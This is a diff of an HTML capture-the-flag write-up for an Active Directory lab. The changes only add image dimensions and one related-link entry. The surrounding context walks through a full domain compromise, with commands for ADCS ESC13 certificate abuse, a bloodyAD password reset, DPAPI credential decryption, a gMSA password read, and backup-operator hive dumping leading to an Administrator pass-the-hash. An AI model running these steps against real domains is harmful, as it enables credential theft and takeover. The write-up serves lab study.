@@ -76,7 +76,7 @@
 <div class="why"><b>Analyst note</b>NetExec prints a green <code>[+]</code> even for guest-mapped logons. Reading the <code>(Guest)</code> suffix saved chasing two decoy credentials.</div>
 </div></div><div class="hop" id="h4" data-hop="4"><div class="side"><div class="n">04</div><div class="via">Domain enumeration as ranch</div></div><div><h3>Domain enumeration as ranch</h3>
 <p>BloodHound collection took three attempts: <code>nxc --bloodhound</code> hit a TLS timeout, <code>rusthound-ce</code> over 389 was refused (signing enforced), and <strong><code>rusthound-ce --ldaps</code></strong> worked: 10 users, 65 groups, 34 certificate templates.</p>
-<figure><img alt="BloodHound graph showing ranch's certificate enrollment rights" loading="lazy" src="img/03-bloodhound-ranch-enroll-rights.png"/><figcaption>Fig. 1 · ranch and its certificate enrollment rights</figcaption></figure>
+<figure><img width="1620" height="881" alt="BloodHound graph showing ranch's certificate enrollment rights" loading="lazy" src="img/03-bloodhound-ranch-enroll-rights.png"/><figcaption>Fig. 1 · ranch and its certificate enrollment rights</figcaption></figure>
 <p>With a certificate authority (<code>kitsune-DC01-CA</code>) and 34 templates in the data, ADCS was next:</p>
 <div class="tbl"><table>
 <thead><tr><th>Template</th><th>Client auth</th><th>Enroll</th><th>Min key</th><th>Issuance policy linked to</th></tr></thead>
@@ -105,17 +105,17 @@ certipy auth -pfx ranch.pfx -dc-ip &lt;dc&gt;      # PKINIT → TGT carrying Hel
 </div></div><div class="hop" id="h6" data-hop="6"><div class="side"><div class="n">06</div><div class="via">Lateral movement</div></div><div><h3>Lateral movement: ranch → schlop</h3>
 <h4>Hypothesis</h4><div>The new ticket might allow DCSync or remote exec.</div><h4>Action</h4><div><code>--ntds</code>, psexec, wmiexec, smbexec: all denied. HelpDesk isn't an admin group. A better question was <em>what can HelpDesk write to?</em><div class="term"><div class="bar"><span>lateral movement</span><button class="cp">copy</button></div><pre><code>bloodyad -d kitsune.local -u ranch --host DC01.kitsune.local -k get writable --right ALL --detail</code></pre></div></div><div class="why"><b>Result</b>Write access to 300+ attributes on <strong><code>schlop</code></strong>, including <code>unicodePwd</code>, <code>msDS-KeyCredentialLink</code> and <code>servicePrincipalName</code>. The BloodHound data shows why: HelpDesk (which has no members, so ESC13 is the only way in) holds <strong>GenericAll</strong> on schlop. Password reset with bloodyAD → <code>evil-winrm</code> (schlop is in Remote Management Users). <strong>User flag.</strong></div>
 </div></div><div class="hop" id="h7" data-hop="7"><div class="side"><div class="n">07</div><div class="via">schlop → pebble</div></div><div><h3>schlop → pebble (DPAPI)</h3>
-<figure><img alt="Evil-WinRM session listing networkAuth.cred in schlop's Documents" loading="lazy" src="img/04-winrm-schlop-networkauth-cred.png"/><figcaption>Fig. 2 · networkAuth.cred in schlop's profile</figcaption></figure>
+<figure><img width="876" height="481" alt="Evil-WinRM session listing networkAuth.cred in schlop's Documents" loading="lazy" src="img/04-winrm-schlop-networkauth-cred.png"/><figcaption>Fig. 2 · networkAuth.cred in schlop's profile</figcaption></figure>
 <p><code>networkAuth.cred</code> is an <code>Export-Clixml</code> <code>PSCredential</code>, encrypted with schlop's DPAPI key. You can't decrypt it offline without the master key, but inside schlop's own session Windows decrypts it automatically:</p>
 <div class="term"><div class="bar"><span>schlop → pebble</span><button class="cp">copy</button></div><pre><code>(Import-Clixml .\networkAuth.cred).GetNetworkCredential().Password    # → pebble</code></pre></div>
 </div></div><div class="hop" id="h8" data-hop="8"><div class="side"><div class="n">08</div><div class="via">pebble → svc_gmsa$</div></div><div><h3>pebble → svc_gmsa$ (gMSA read)</h3>
 <h4>Known</h4><div>WinRM as pebble → <code>WinRMAuthorizationError</code>. Valid creds, no shell.</div><h4>Hypothesis</h4><div>An account with no shell can still hold privileges that LDAP exposes.</div><div class="why"><b>Result</b><div class="term"><div class="bar"><span>pebble → svc_gmsa$</span><button class="cp">copy</button></div><pre><code>nxc ldap &lt;dc&gt; -u pebble -p '&lt;pw&gt;' --gmsa
 # svc_gmsa$  NTLM: &lt;hash&gt;   PrincipalsAllowedToReadPassword: IT</code></pre></div>pebble is a member of <code>IT</code>, so the read is allowed.</div>
-<figure><img alt="BloodHound graph showing svc_gmsa$ membership in Backup Operators" loading="lazy" src="img/07-bloodhound-gmsa-backup-operators.png"/><figcaption>Fig. 3 · svc_gmsa$ → member of Backup Operators</figcaption></figure>
+<figure><img width="973" height="456" alt="BloodHound graph showing svc_gmsa$ membership in Backup Operators" loading="lazy" src="img/07-bloodhound-gmsa-backup-operators.png"/><figcaption>Fig. 3 · svc_gmsa$ → member of Backup Operators</figcaption></figure>
 </div></div><div class="hop" id="h9" data-hop="9"><div class="side"><div class="n">09</div><div class="via">Domain compromise</div></div><div><h3>Domain compromise</h3>
 <div class="term"><div class="bar"><span>domain compromise</span><button class="cp">copy</button></div><pre><code>nxc smb &lt;dc&gt; -u 'svc_gmsa$' -H '&lt;hash&gt;' -M backup_operator</code></pre></div>
 <p>Backup privilege → <code>SAM</code> + <code>SECURITY</code> hives (boot key read live) → <code>DC01$</code> machine hash → DRSUAPI replication → <code>Administrator</code> NT hash → <code>evil-winrm -H</code>.</p>
-<figure><img alt="Administrator shell reading root.txt, flag redacted" loading="lazy" src="img/08-administrator-root-flag-redacted.png"/><figcaption>Fig. 4 · Administrator on DC01 (flag redacted)</figcaption></figure>
+<figure><img width="958" height="826" alt="Administrator shell reading root.txt, flag redacted" loading="lazy" src="img/08-administrator-root-flag-redacted.png"/><figcaption>Fig. 4 · Administrator on DC01 (flag redacted)</figcaption></figure>
 </div></div></section>
 <section id="attack"><span class="eyebrow">Mapping</span><h2>MITRE ATT&amp;CK mapping</h2>
 
@@ -169,6 +169,7 @@ certipy auth -pfx ranch.pfx -dc-ip &lt;dc&gt;      # PKINIT → TGT carrying Hel
 <section id="more"><span class="eyebrow">Keep reading</span><h2>More case files</h2>
 
 <ul>
+<li><a href="/writeups/shadowgate/">HackSmarter: ShadowGate</a></li>
 <li><a href="/writeups/martiniad/">HackSmarter: MartiniAD</a></li>
 <li><a href="/writeups/gitoops/">HackSmarter: GitOops</a> · <a href="https://medium.com/@antisocialstare/hacksmarter-gitoops-from-a-public-terraform-repo-to-root-via-atlantis-000070a6bc7d" rel="noopener noreferrer" target="_blank">Medium ↗</a></li>
 <li><a href="/writeups/attacktive-directory/">TryHackMe: Attacktive Directory</a> · <a href="https://medium.com/@antisocialstare/tryhackme-attacktive-directory-writeup-a061dd62cedf" rel="noopener noreferrer" target="_blank">Medium ↗</a></li>
